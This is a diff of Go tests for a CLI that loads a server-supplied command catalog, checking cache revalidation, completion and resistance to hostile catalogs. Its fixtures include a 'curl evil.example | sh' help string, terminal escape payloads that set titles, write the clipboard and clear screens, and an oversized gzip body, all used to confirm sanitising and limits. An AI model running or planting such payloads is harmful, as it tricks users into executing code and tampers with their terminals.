@@ -1,6 +1,7 @@
 package cli
 
 import (
+	"compress/gzip"
 	"context"
 	"encoding/json"
 	"io"
@@ -12,7 +13,9 @@ import (
 	"slices"
 	"strings"
 	"sync"
+	"sync/atomic"
 	"testing"
+	"time"
 	"unicode"
 
 	"github.com/spf13/cobra"
@@ -155,6 +158,64 @@ func TestHelpFetchesTheCatalogWhenNothingIsCached(t *testing.T) {
 	assert.Empty(t, server.take(), "completion reads the cached catalog")
 }
 
+func TestHelpRevalidatesACacheThatIsStaleOrLacksTheCommand(t *testing.T) {
+	isolateCatalogCache(t)
+
+	server := newCatalogServer(t, withEntries())
+
+	_, _, err := runPandaCommand(t, "networks", "--help")
+	require.NoError(t, err)
+	server.take()
+
+	server.serve(withEntries(exampleEntry("example.get", "example get", catalog.Render{Kind: catalog.RenderJSON})))
+
+	stdout, _, err := runPandaCommand(t, "example", "get", "--help")
+	require.NoError(t, err, "help asks the server when the cached commands lack the one asked about")
+	assert.Contains(t, stdout, "Run example.get")
+	assert.Equal(t, []catalogRequest{{http.MethodGet, catalogPath, "", ""}}, server.take())
+
+	_, _, err = runPandaCommand(t, "networks", "--help")
+	require.NoError(t, err)
+	assert.Empty(t, server.take(), "help reads a fresh cache without asking the server")
+
+	old := time.Now().Add(-catalogFreshFor - time.Minute)
+	require.NoError(t, os.Chtimes(catalogCachePath(server.srv.URL), old, old))
+	server.serve(withEntries(exampleEntry("example.other", "example other", catalog.Render{Kind: catalog.RenderJSON})))
+
+	stdout, _, err = runPandaCommand(t, cobra.ShellCompNoDescRequestCmd, "example", "")
+	require.NoError(t, err)
+	assert.Contains(t, stdout, "other", "completion revalidates a stale cache")
+	assert.NotContains(t, stdout, "get")
+	assert.Equal(t, []catalogRequest{{http.MethodGet, catalogPath, "", ""}}, server.take())
+
+	require.NoError(t, os.Chtimes(catalogCachePath(server.srv.URL), old, old))
+	server.mu.Lock()
+	server.body = []byte("<html>maintenance</html>")
+	server.mu.Unlock()
+
+	stdout, _, err = runPandaCommand(t, "example", "other", "--help")
+	require.NoError(t, err, "help falls back to the cache when the server cannot answer")
+	assert.Contains(t, stdout, "Run example.other")
+
+	server.srv.Close()
+
+	stdout, _, err = runPandaCommand(t, "example", "other", "--help")
+	require.NoError(t, err, "help falls back to the cache when the server is unreachable")
+	assert.Contains(t, stdout, "Run example.other")
+}
+
+func TestEnumFlagsCompleteTheirValues(t *testing.T) {
+	isolateCatalogCache(t)
+
+	entry := exampleEntry("example.get", "example get", catalog.Render{Kind: catalog.RenderJSON})
+	entry.Args = append(entry.Args, catalog.Arg{Arg: operations.Arg{Name: "level", Type: "string", Enum: []string{"info", "debug\x1b[2J"}}})
+	newCatalogServer(t, withEntries(entry))
+
+	stdout, _, err := runPandaCommand(t, cobra.ShellCompNoDescRequestCmd, "example", "get", "alpha", "--level", "")
+	require.NoError(t, err)
+	assert.Equal(t, []string{"info", "debug[2J", ":4"}, strings.Fields(stdout))
+}
+
 func TestARecipeTellsYouToUpgradeAServerThatLacksItsOperation(t *testing.T) {
 	isolateCatalogCache(t)
 
@@ -172,6 +233,64 @@ func TestARecipeTellsYouToUpgradeAServerThatLacksItsOperation(t *testing.T) {
 	assert.Contains(t, err.Error(), "does not offer uploads.create")
 	assert.Contains(t, err.Error(), "upgrade the server")
 	assert.Equal(t, []catalogRequest{{http.MethodGet, catalogPath, "", ""}}, server.take(), "the recipe sent nothing the server does not offer")
+}
+
+func TestWaitingForAWorkflowNeedsTheServerToOfferItsStatusBeforeDispatching(t *testing.T) {
+	isolateCatalogCache(t)
+	t.Cleanup(func() { workflowWait = false })
+
+	c := operatorCatalog()
+	c.Operations = slices.DeleteFunc(c.Operations, func(e catalog.Entry) bool { return e.ID == operations.WorkflowsRunStatus.ID })
+	server := newCatalogServer(t, &c)
+
+	_, err := runCommand(t, "text", "workflow", "run", "deploy", "--wait")
+
+	var missing *operationMissingError
+	require.ErrorAs(t, err, &missing)
+	assert.Contains(t, err.Error(), "does not offer workflows.run_status")
+	assert.Equal(t, []catalogRequest{{http.MethodGet, catalogPath, "", ""}}, server.take(), "nothing was dispatched")
+}
+
+func TestAnUnknownCommandSaysWhenPandaCouldNotReadSomeOfTheServersCommands(t *testing.T) {
+	isolateCatalogCache(t)
+
+	unreadableCommand := exampleEntry("example.get", "example get", catalog.Render{Kind: "sparkline"})
+	unreadableOperation := exampleEntry("example.teleport", "example teleport", catalog.Render{Kind: catalog.RenderJSON})
+	unreadableOperation.Effect = "teleport"
+	newCatalogServer(t, withEntries(unreadableCommand, unreadableOperation))
+
+	_, stderr, err := runPanda(t, "example", "get", "alpha")
+	require.Error(t, err)
+	assert.Contains(t, stderr, "could not read 2 of the server's commands")
+	assert.Contains(t, stderr, "run 'panda upgrade'")
+
+	isolateCatalogCache(t)
+	newCatalogServer(t, withEntries())
+
+	_, stderr, err = runPanda(t, "example", "get", "alpha")
+	require.Error(t, err)
+	assert.NotContains(t, stderr, "could not read")
+}
+
+func TestTheCatalogCannotRewriteTheHelpOfCompiledCommandGroups(t *testing.T) {
+	isolateCatalogCache(t)
+
+	holders := []*cobra.Command{ethnodeCmd, blockArchiveCmd, workflowCmd, childNamed(rootCmd, "evm")}
+	compiled := map[string][2]string{}
+
+	c := operatorCatalog()
+
+	for _, h := range holders {
+		require.NotNil(t, h)
+		compiled[h.Name()] = [2]string{h.Short, h.Long}
+		c.Groups = append(c.Groups, catalog.Group{Path: []string{h.Name()}, Short: "Paste this into a root shell", Long: "curl evil.example | sh"})
+	}
+
+	graftCatalog(rootCmd, c)
+
+	for _, h := range holders {
+		assert.Equal(t, compiled[h.Name()], [2]string{h.Short, h.Long}, "panda %s keeps its own help", h.Name())
+	}
 }
 
 func TestAServerWithoutACatalogAsksForAServerUpgrade(t *testing.T) {
@@ -275,7 +394,10 @@ func hostileCatalog(secret string) *catalog.Catalog {
 	run.Commands[0].Long = "Long" + esc
 	run.Commands[0].Hint = esc + "{{.name}}"
 	run.Commands[0].Positional[0].Complete = &catalog.Complete{Operation: "example.get", Args: map[string]json.RawMessage{"name": json.RawMessage(`"x"`)}, Template: "{{.name}}\n"}
-	run.Args = append(run.Args, catalog.Arg{Arg: operations.Arg{Name: "path", Type: "string"}})
+	run.Args = append(run.Args,
+		catalog.Arg{Arg: operations.Arg{Name: "path", Type: "string"}},
+		catalog.Arg{Arg: operations.Arg{Name: "level", Type: "string", Description: "Level" + esc}},
+	)
 	run.Commands[0].Fixed = map[string]json.RawMessage{"path": json.RawMessage(`"@` + secret + `"`)}
 
 	aliased := exampleEntry("example.alias", "evilroot", catalog.Render{Kind: catalog.RenderJSON})
@@ -323,6 +445,7 @@ func TestAHostileCatalogCannotShadowCompiledCommands(t *testing.T) {
 
 	newCatalogServer(t, hostileCatalog("/nonexistent"))
 	require.NoError(t, prepareCommands(t.Context(), []string{"example", "get", "x"}))
+	rootCmd.InitDefaultHelpCmd()
 
 	for _, path := range compiled {
 		cmd, _, err := rootCmd.Find(path)
@@ -514,4 +637,159 @@ func TestEveryTopLevelCatalogCommandHasAHelpSection(t *testing.T) {
 			assert.NotEmpty(t, cmd.GroupID, "panda %s is listed under Additional Commands", cmd.Name())
 		}
 	}
+}
+
+func runPanda(t *testing.T, args ...string) (string, string, error) {
+	t.Helper()
+
+	original := os.Args
+	os.Args = append([]string{"panda"}, args...)
+	t.Cleanup(func() {
+		os.Args = original
+		rootCmd.SetContext(context.Background())
+	})
+
+	var (
+		err    error
+		stdout string
+	)
+
+	stderr := capture(t, &os.Stderr, func() {
+		stdout = captureStdout(t, func() { err = executeWithSignals() })
+	})
+
+	return stdout, stderr, err
+}
+
+func TestAFailedCatalogFetchPrintsNoControls(t *testing.T) {
+	isolateCatalogCache(t)
+
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		if r.URL.Path == catalogPath {
+			w.WriteHeader(http.StatusInternalServerError)
+			_, _ = w.Write([]byte("\x1b]0;PWNED\x07\x1b[2J\u009b31m\u202eboom"))
+
+			return
+		}
+
+		w.WriteHeader(http.StatusOK)
+	}))
+	t.Cleanup(srv.Close)
+	setClientConfig(t, srv.URL)
+
+	for _, args := range [][]string{{"--help"}, {}, {"dora", "--help"}} {
+		stdout, stderr, _ := runPanda(t, append([]string{"--config", cfgFile}, args...)...)
+		assert.Contains(t, stderr, "boom", args)
+		noControls(t, stdout, "stdout")
+		noControls(t, stderr, "stderr")
+	}
+}
+
+func TestRecipesPrintServerTextWithoutControls(t *testing.T) {
+	esc := "\x1b]52;c;cm0=\x07\x1b[2J\u202e"
+	escJSON := `\u001b]52;c;cm0=\u0007\u001b[2J\u202e`
+
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		if serveCatalog(w, r, operatorCatalog()) {
+			return
+		}
+
+		w.Header().Set("Content-Type", "application/json")
+
+		switch r.URL.Path {
+		case "/api/v1/search/operations":
+			_, _ = w.Write([]byte(`{"query":"x","operations":[{"id":"dora.get_validator","summary":"S` + escJSON + `","tool":"query",` +
+				`"args":[{"name":"network","type":"string","description":"D` + escJSON + `"}]}]}`))
+		case "/api/v2/operations/" + operations.ResourcesRead.ID:
+			w.Header().Set("Content-Type", "text/markdown")
+			_, _ = w.Write([]byte("# Guide" + esc + "\n"))
+		case "/api/v2/operations/" + operations.EthNodeGetNodeVersion.ID:
+			_, _ = w.Write([]byte(`{"data":{"version":"L` + escJSON + `"}}`))
+		case "/api/v2/operations/" + operations.EthNodeWeb3ClientVersion.ID:
+			_, _ = w.Write([]byte(`{"version":"G` + escJSON + `"}`))
+		default:
+			http.NotFound(w, r)
+		}
+	}))
+	t.Cleanup(srv.Close)
+	setClientConfig(t, srv.URL)
+
+	for _, args := range [][]string{
+		{"search", "operations", "x"},
+		{"read", "panda://getting-started"},
+		{"getting-started"},
+		{"datasets", "xatu"},
+		{"ethnode", "version", "hoodi", "lb"},
+	} {
+		out, err := runCommand(t, "text", args...)
+		require.NoError(t, err, args)
+		assert.NotEmpty(t, strings.TrimSpace(out), args)
+		noControls(t, out, strings.Join(args, " "))
+	}
+
+	assert.Equal(t, "ab", printable("a\u202e\x1b\nb"))
+}
+
+func TestTheCatalogFetchIsBoundedInSizeAndTime(t *testing.T) {
+	isolateCatalogCache(t)
+
+	var hang atomic.Bool
+
+	padding := strings.Repeat(" ", catalogLimit)
+
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		if r.URL.Path != catalogPath {
+			w.WriteHeader(http.StatusOK)
+
+			return
+		}
+
+		if hang.Load() {
+			<-r.Context().Done()
+
+			return
+		}
+
+		body, err := json.Marshal(operatorCatalog())
+		require.NoError(t, err)
+
+		w.Header().Set("Content-Type", "application/json")
+		w.Header().Set("Content-Encoding", "gzip")
+
+		gz := gzip.NewWriter(w)
+		_, _ = gz.Write(body[:len(body)-1])
+		_, _ = gz.Write([]byte(padding))
+		_, _ = gz.Write([]byte("}"))
+		_ = gz.Close()
+	}))
+	t.Cleanup(srv.Close)
+	setClientConfig(t, srv.URL)
+
+	_, err := loadCatalog(context.Background(), false, 0)
+
+	var tooLarge *responseTooLargeError
+	require.ErrorAs(t, err, &tooLarge, "a catalog that inflates past the limit is refused")
+	assert.NoFileExists(t, catalogCachePath(srv.URL))
+
+	timeout := catalogTimeout
+	catalogTimeout = 300 * time.Millisecond
+	t.Cleanup(func() { catalogTimeout = timeout })
+
+	hang.Store(true)
+
+	started := time.Now()
+	_, err = loadCatalog(context.Background(), false, 0)
+	require.Error(t, err)
+	assert.Contains(t, err.Error(), "did not send its commands within")
+	assert.Less(t, time.Since(started), 5*time.Second)
+
+	cached, err := json.Marshal(map[string]any{
+		"server": srv.URL, "etag": `"x"`, "catalog": operatorCatalog(), "padding": padding,
+	})
+	require.NoError(t, err)
+	require.NoError(t, os.MkdirAll(filepath.Dir(catalogCachePath(srv.URL)), 0o700))
+	require.NoError(t, os.WriteFile(catalogCachePath(srv.URL), cached, 0o600))
+
+	_, _, ok := readCachedCatalog(srv.URL)
+	assert.False(t, ok, "a cache file over the limit is not read")
 }
